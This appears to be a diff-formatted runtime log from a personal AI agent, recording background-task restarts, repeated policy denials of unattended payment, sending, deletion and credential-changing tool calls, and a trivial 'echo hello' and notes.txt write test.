+2026-12-24 23:32:42 EVENT bg_recovered severity=info title='مهام خلفية استؤنفت بعد إعادة تشغيل'
+2026-12-24 23:32:42 EVENT digest severity=info title='ملخص استباقي'
+2026-12-24 23:32:42 EVENT bg_done severity=success title='مهمة خلفية خلصت: بعد ريستارت'
+2026-12-24 23:36:03 BG recovered after restart: ['bg-0e30cc2c9b']
+2026-12-24 23:36:03 EVENT bg_recovered severity=info title='مهام خلفية استؤنفت بعد إعادة تشغيل'
+2026-12-24 23:36:03 EVENT digest severity=info title='ملخص استباقي'
+2026-12-24 23:36:03 EVENT bg_done severity=success title='مهمة خلفية خلصت: بعد ريستارت'
+2026-12-24 23:36:08 AGENT-TOOL HARD-DENY laptop_shell: money: payments, purchases and card details never run unattended
+2026-12-24 23:36:08 AGENT-TOOL HARD-DENY laptop_shell: money: payments, purchases and card details never run unattended
+2026-12-24 23:36:08 AGENT-TOOL HARD-DENY laptop_shell: money: payments, purchases and card details never run unattended
+2026-12-24 23:36:08 AGENT-TOOL HARD-DENY integration_send: send: sending as him needs a human approval in the app
+2026-12-24 23:36:08 AGENT-TOOL HARD-DENY laptop_shell: delete: deleting outside the work folder never runs unattended
+2026-12-24 23:36:08 AGENT-TOOL HARD-DENY laptop_shell: delete: deleting outside the work folder never runs unattended
+2026-12-24 23:36:08 AGENT-TOOL HARD-DENY integration_delete: delete: deletes need a human approval in the app
+2026-12-24 23:36:08 AGENT-TOOL HARD-DENY laptop_shell: credentials: changing passwords, tokens or keys never runs unattended
+2026-12-24 23:36:08 AGENT-TOOL HARD-DENY laptop_shell: credentials: changing passwords, tokens or keys never runs unattended
+2026-12-24 23:36:08 AGENT-TOOL laptop_shell: "{'command': 'echo hello'}"
+2026-12-24 23:36:08 AGENT-TOOL write_file: "{'path': 'notes.txt', 'content': 'x'}"
+2026-12-24 23:36:08 EVENT approved_write severity=info title='اتكتب ملف: notes.txt'
+2026-12-25 02:30:40 AGENT-TOOL HARD-DENY laptop_shell: money: payments, purchases and card details never run unattended
+2026-12-25 02:30:40 AGENT-TOOL HARD-DENY laptop_shell: money: payments, purchases and card details never run unattended
+2026-12-25 02:30:40 AGENT-TOOL HARD-DENY laptop_shell: money: payments, purchases and card details never run unattended
+2026-12-25 02:30:40 AGENT-TOOL HARD-DENY integration_send: send: sending as him needs a human approval in the app
+2026-12-25 02:30:40 AGENT-TOOL HARD-DENY laptop_shell: delete: deleting outside the work folder never runs unattended
+2026-12-25 02:30:40 AGENT-TOOL HARD-DENY laptop_shell: delete: deleting outside the work folder never runs unattended
+2026-12-25 02:30:40 AGENT-TOOL HARD-DENY integration_delete: delete: deletes need a human approval in the app
+2026-12-25 02:30:40 AGENT-TOOL HARD-DENY laptop_shell: credentials: changing passwords, tokens or keys never runs unattended
+2026-12-25 02:30:40 AGENT-TOOL HARD-DENY laptop_shell: credentials: changing passwords, tokens or keys never runs unattended
+2026-12-25 02:30:40 AGENT-TOOL laptop_shell: "{'command': 'echo hello'}"
+2026-12-25 02:30:40 AGENT-TOOL write_file: "{'path': 'notes.txt', 'content': 'x'}"
+2026-12-25 02:30:41 EVENT approved_write severity=info title='اتكتب ملف: notes.txt'
+2026-12-25 02:30:42 BG recovered after restart: ['bg-10b65406ad']
+2026-12-25 02:30:42 EVENT bg_recovered severity=info title='مهام خلفية استؤنفت بعد إعادة تشغيل'
+2026-12-25 02:30:42 EVENT digest severity=info title='ملخص استباقي'
+2026-12-25 02:30:42 EVENT bg_done severity=success title='مهمة خلفية خلصت: بعد ريستارت'
+2026-12-25 02:31:11 BG recovered after restart: ['bg-258b3269a3']
+2026-12-25 02:31:11 EVENT bg_recovered severity=info title='مهام خلفية استؤنفت بعد إعادة تشغيل'
+2026-12-25 02:31:11 EVENT digest severity=info title='ملخص استباقي'
+2026-12-25 02:31:11 EVENT bg_done severity=success title='مهمة خلفية خلصت: بعد ريستارت'
+2026-12-25 02:31:12 AGENT-TOOL HARD-DENY laptop_shell: money: payments, purchases and card details never run unattended
+2026-12-25 02:31:12 AGENT-TOOL HARD-DENY laptop_shell: money: payments, purchases and card details never run unattended
+2026-12-25 02:31:12 AGENT-TOOL HARD-DENY laptop_shell: money: payments, purchases and card details never run unattended
+2026-12-25 02:31:12 AGENT-TOOL HARD-DENY integration_send: send: sending as him needs a human approval in the app
+2026-12-25 02:31:12 AGENT-TOOL HARD-DENY laptop_shell: delete: deleting outside the work folder never runs unattended
+2026-12-25 02:31:12 AGENT-TOOL HARD-DENY laptop_shell: delete: deleting outside the work folder never runs unattended
+2026-12-25 02:31:12 AGENT-TOOL HARD-DENY integration_delete: delete: deletes need a human approval in the app
+2026-12-25 02:31:12 AGENT-TOOL HARD-DENY laptop_shell: credentials: changing passwords, tokens or keys never runs unattended
+2026-12-25 02:31:12 AGENT-TOOL HARD-DENY laptop_shell: credentials: changing passwords, tokens or keys never runs unattended
+2026-12-25 02:31:12 AGENT-TOOL laptop_shell: "{'command': 'echo hello'}"
+2026-12-25 02:31:12 AGENT-TOOL write_file: "{'path': 'notes.txt', 'content': 'x'}"
+2026-12-25 02:31:12 EVENT approved_write severity=info title='اتكتب ملف: notes.txt'
+2026-12-25 02:32:05 BG recovered after restart: ['bg-07255e3113']
+2026-12-25 02:32:05 EVENT bg_recovered severity=info title='مهام خلفية استؤنفت بعد إعادة تشغيل'
+2026-12-25 02:32:05 EVENT digest severity=info title='ملخص استباقي'
+2026-12-25 02:32:05 EVENT bg_done severity=success title='مهمة خلفية خلصت: بعد ريستارت'
+2026-12-25 02:32:06 AGENT-TOOL HARD-DENY laptop_shell: money: payments, purchases and card details never run unattended
+2026-12-25 02:32:06 AGENT-TOOL HARD-DENY laptop_shell: money: payments, purchases and card details never run unattended
+2026-12-25 02:32:06 AGENT-TOOL HARD-DENY laptop_shell: money: payments, purchases and card details never run unattended
+2026-12-25 02:32:06 AGENT-TOOL HARD-DENY integration_send: send: sending as him needs a human approval in the app
+2026-12-25 02:32:06 AGENT-TOOL HARD-DENY laptop_shell: delete: deleting outside the work folder never runs unattended
+2026-12-25 02:32:06 AGENT-TOOL HARD-DENY laptop_shell: delete: deleting outside the work folder never runs unattended
+2026-12-25 02:32:06 AGENT-TOOL HARD-DENY integration_delete: delete: deletes need a human approval in the app
+2026-12-25 02:32:06 AGENT-TOOL HARD-DENY laptop_shell: credentials: changing passwords, tokens or keys never runs unattended
+2026-12-25 02:32:06 AGENT-TOOL HARD-DENY laptop_shell: credentials: changing passwords, tokens or keys never runs unattended
+2026-12-25 02:32:06 AGENT-TOOL laptop_shell: "{'command': 'echo hello'}"
+2026-12-25 02:32:06 AGENT-TOOL write_file: "{'path': 'notes.txt', 'content': 'x'}"
+2026-12-25 02:32:06 EVENT approved_write severity=info title='اتكتب ملف: notes.txt'
+2026-12-25 02:32:41 BG recovered after restart: ['bg-9b126906b4']
+2026-12-25 02:32:41 EVENT bg_recovered severity=info title='مهام خلفية استؤنفت بعد إعادة تشغيل'
+2026-12-25 02:32:41 EVENT digest severity=info title='ملخص استباقي'
+2026-12-25 02:32:41 EVENT bg_done severity=success title='مهمة خلفية خلصت: بعد ريستارت'
+2026-12-25 02:32:42 AGENT-TOOL HARD-DENY laptop_shell: money: payments, purchases and card details never run unattended
+2026-12-25 02:32:42 AGENT-TOOL HARD-DENY laptop_shell: money: payments, purchases and card details never run unattended
+2026-12-25 02:32:42 AGENT-TOOL HARD-DENY laptop_shell: money: payments, purchases and card details never run unattended
+2026-12-25 02:32:42 AGENT-TOOL HARD-DENY integration_send: send: sending as him needs a human approval in the app
+2026-12-25 02:32:42 AGENT-TOOL HARD-DENY laptop_shell: delete: deleting outside the work folder never runs unattended
+2026-12-25 02:32:42 AGENT-TOOL HARD-DENY laptop_shell: delete: deleting outside the work folder never runs unattended
+2026-12-25 02:32:42 AGENT-TOOL HARD-DENY integration_delete: delete: deletes need a human approval in the app
+2026-12-25 02:32:42 AGENT-TOOL HARD-DENY laptop_shell: credentials: changing passwords, tokens or keys never runs unattended
+2026-12-25 02:32:42 AGENT-TOOL HARD-DENY laptop_shell: credentials: changing passwords, tokens or keys never runs unattended
+2026-12-25 02:32:42 AGENT-TOOL laptop_shell: "{'command': 'echo hello'}"
+2026-12-25 02:32:42 AGENT-TOOL write_file: "{'path': 'notes.txt', 'content': 'x'}"
+2026-12-25 02:32:42 EVENT approved_write severity=info title='اتكتب ملف: notes.txt'
+2026-12-25 03:07:51 BG recovered after restart: ['bg-008fc39abc']
+2026-12-25 03:07:51 EVENT bg_recovered severity=info title='مهام خلفية استؤنفت بعد إعادة تشغيل'
+2026-12-25 03:07:51 EVENT digest severity=info title='ملخص استباقي'
+2026-12-25 03:07:51 EVENT bg_done severity=success title='مهمة خلفية خلصت: بعد ريستارت'
+2026-12-25 03:13:10 BG recovered after restart: ['bg-c1c12e285e']
+2026-12-25 03:13:10 EVENT bg_recovered severity=info title='مهام خلفية استؤنفت بعد إعادة تشغيل'
+2026-12-25 03:13:10 EVENT digest severity=info title='ملخص استباقي'
+2026-12-25 03:13:10 EVENT bg_done severity=success title='مهمة خلفية خلصت: بعد ريستارت'
+2026-12-25 04:01:51 BG recovered after restart: ['bg-dad5bcda12']
+2026-12-25 04:01:51 EVENT bg_recovered severity=info title='مهام خلفية استؤنفت بعد إعادة تشغيل'
+2026-12-25 04:01:51 EVENT digest severity=info title='ملخص استباقي'
+2026-12-25 04:01:51 EVENT bg_done severity=success title='مهمة خلفية خلصت: بعد ريستارت'
+2026-12-25 04:03:10 AGENT-TOOL HARD-DENY laptop_shell: money: payments, purchases and card details never run unattended
+2026-12-25 04:03:10 AGENT-TOOL HARD-DENY laptop_shell: money: payments, purchases and card details never run unattended
+2026-12-25 04:03:10 AGENT-TOOL HARD-DENY laptop_shell: money: payments, purchases and card details never run unattended
+2026-12-25 04:03:10 AGENT-TOOL HARD-DENY integration_send: send: sending as him needs a human approval in the app
+2026-12-25 04:03:10 AGENT-TOOL HARD-DENY laptop_shell: delete: deleting outside the work folder never runs unattended
+2026-12-25 04:03:10 AGENT-TOOL HARD-DENY laptop_shell: delete: deleting outside the work folder never runs unattended
+2026-12-25 04:03:10 AGENT-TOOL HARD-DENY integration_delete: delete: deletes need a human approval in the app
+2026-12-25 04:03:10 AGENT-TOOL HARD-DENY laptop_shell: credentials: changing passwords, tokens or keys never runs unattended
+2026-12-25 04:03:10 AGENT-TOOL HARD-DENY laptop_shell: credentials: changing passwords, tokens or keys never runs unattended
+2026-12-25 04:03:10 AGENT-TOOL laptop_shell: "{'command': 'echo hello'}"
+2026-12-25 04:03:10 AGENT-TOOL write_file: "{'path': 'notes.txt', 'content': 'x'}"
+2026-12-25 04:03:10 EVENT approved_write severity=info title='اتكتب ملف: notes.txt'
+2026-12-25 04:03:10 BG recovered after restart: ['bg-9b9776bd79']
+2026-12-25 04:03:10 EVENT bg_recovered severity=info title='مهام خلفية استؤنفت بعد إعادة تشغيل'
+2026-12-25 04:03:10 EVENT digest severity=info title='ملخص استباقي'
+2026-12-25 04:03:10 EVENT bg_done severity=success title='مهمة خلفية خلصت: بعد ريستارت'
+2026-12-25 04:39:14 BG recovered after restart: ['bg-2fe574bd07']
+2026-12-25 04:39:14 EVENT bg_recovered severity=info title='مهام خلفية استؤنفت بعد إعادة تشغيل'
+2026-12-25 04:39:14 EVENT digest severity=info title='ملخص استباقي'
+2026-12-25 04:39:14 EVENT bg_done severity=success title='مهمة خلفية خلصت: بعد ريستارت'
